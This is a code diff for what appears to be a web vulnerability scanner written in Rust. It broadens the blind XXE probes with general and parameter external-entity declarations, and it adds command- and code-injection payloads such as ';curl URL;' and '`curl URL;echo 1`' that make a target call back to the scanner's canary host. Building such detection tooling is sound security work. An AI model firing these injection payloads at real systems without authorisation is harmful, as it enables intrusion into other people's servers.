@@ -211,6 +211,14 @@ impl ActiveCheck for SsrfOast {
 
 struct BlindXxe;
 
+/// Declarations that make a parser fetch `url`, as a general entity (`&vane;`)
+/// and as a parameter entity: parsers are often configured to refuse only the
+/// first kind. The general one is declared first because a parser that skips
+/// parameter entities ignores the declarations after one.
+fn external_entities(url: &str) -> String {
+    format!("<!ENTITY vane SYSTEM \"{url}\"><!ENTITY % vaneparam SYSTEM \"{url}\"> %vaneparam;")
+}
+
 fn looks_like_xml(ctx: &ActiveCheckContext<'_>) -> bool {
     let req = &ctx.exchange.request;
     let content_type = req
@@ -248,18 +256,39 @@ impl ActiveCheck for BlindXxe {
             let Some(oast) = ctx.oast else {
                 return vec![];
             };
-            if !looks_like_xml(ctx) {
-                return vec![];
-            }
             let base = &ctx.exchange.request;
             let mut probes = Vec::new();
+            if !looks_like_xml(ctx) {
+                // A form or JSON endpoint may accept XML as well.
+                let payload = oast.mint(oast_spec(
+                    ctx,
+                    self.issue_def_id(),
+                    "(body sent as XML)",
+                    "The XML parser resolved an external entity.".into(),
+                ));
+                let dtd = format!("<!DOCTYPE root [{}]>", external_entities(&payload.url));
+                let request =
+                    crate::active_more::as_xml(base, ctx.insertion_points, &dtd, |_, _| {
+                        "&vane;".to_string()
+                    });
+                let Some(request) = request else {
+                    return vec![];
+                };
+                if let Ok(response) = ctx.http.send(request.clone()).await {
+                    probes.push(Probe {
+                        id: payload.id,
+                        parameter: "(body sent as XML)".into(),
+                        exchange: HttpExchange::observed(request, response),
+                    });
+                }
+            }
 
             // One payload per whole-body insertion point. The entity is both
             // defined and referenced so a parser that resolves it must fetch.
             for ip in ctx
                 .insertion_points
                 .iter()
-                .filter(|ip| ip.kind == InsertionKind::EntireBody)
+                .filter(|ip| ip.kind == InsertionKind::EntireBody && looks_like_xml(ctx))
             {
                 let payload = oast.mint(oast_spec(
                     ctx,
@@ -269,9 +298,9 @@ impl ActiveCheck for BlindXxe {
                 ));
                 let document = format!(
                     "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n\
-                     <!DOCTYPE vane [ <!ENTITY vane SYSTEM \"{}\"> ]>\n\
+                     <!DOCTYPE vane [{}]>\n\
                      <vane>&vane;</vane>",
-                    payload.url
+                    external_entities(&payload.url)
                 );
                 let request = ip.build_request(base, document.as_bytes());
                 let Ok(response) = ctx.http.send(request.clone()).await else {
@@ -340,11 +369,13 @@ impl ActiveCheck for BlindCmdInjection {
                     &ip.name,
                     "A shell metacharacter caused command execution.".into(),
                 ));
-                // Two syntaxes with the same canary; one callback proves it.
+                // Same canary in each syntax; one callback proves it.
                 for value in [
                     format!(";curl {};", payload.url),
                     format!("|curl {}|", payload.url),
+                    format!("`curl {};echo 1`", payload.url),
                 ] {
+                    let value = crate::helpers::keep_argument(ip, &value);
                     let request =
                         ip.build_request(base, &crate::helpers::encode_splice(ip, &value));
                     if let Ok(response) = ctx.http.send(request.clone()).await {
@@ -566,6 +597,7 @@ impl ActiveCheck for GadgetCheck {
                     let value = template
                         .replace("{url}", &payload.url)
                         .replace("{domain}", &payload.domain);
+                    let value = crate::helpers::keep_argument(ip, &value);
                     let request =
                         ip.build_request(base, &crate::helpers::encode_splice(ip, &value));
                     if let Ok(response) = ctx.http.send(request.clone()).await {
@@ -685,6 +717,7 @@ impl ActiveCheck for TemplateGadgetCheck {
                 ));
                 for template in self.0.templates {
                     let value = template.replace("{url}", &payload.url);
+                    let value = crate::helpers::keep_argument(ip, &value);
                     let request =
                         ip.build_request(base, &crate::helpers::encode_splice(ip, &value));
                     if let Ok(response) = ctx.http.send(request.clone()).await {
@@ -762,7 +795,8 @@ const RUBY_CODE_INJECTION: CodeInjection = CodeInjection {
     check_id: "codeinjection.ruby",
     issue_def_id: 1052416,
     language: "Ruby",
-    templates: &["`curl {url}`", "%x(curl {url})", "system('curl {url}')"],
+    // No backticks: a shell runs those too, see `cmdi.oast`.
+    templates: &["%x(curl {url})", "system('curl {url}')"],
 };
 
 const PYTHON_CODE_INJECTION: CodeInjection = CodeInjection {
@@ -831,6 +865,7 @@ impl ActiveCheck for CodeInjection {
                 ));
                 for template in self.templates {
                     let value = template.replace("{url}", &payload.url);
+                    let value = crate::helpers::keep_argument(ip, &value);
                     let request =
                         ip.build_request(base, &crate::helpers::encode_splice(ip, &value));
                     if let Ok(response) = ctx.http.send(request.clone()).await {
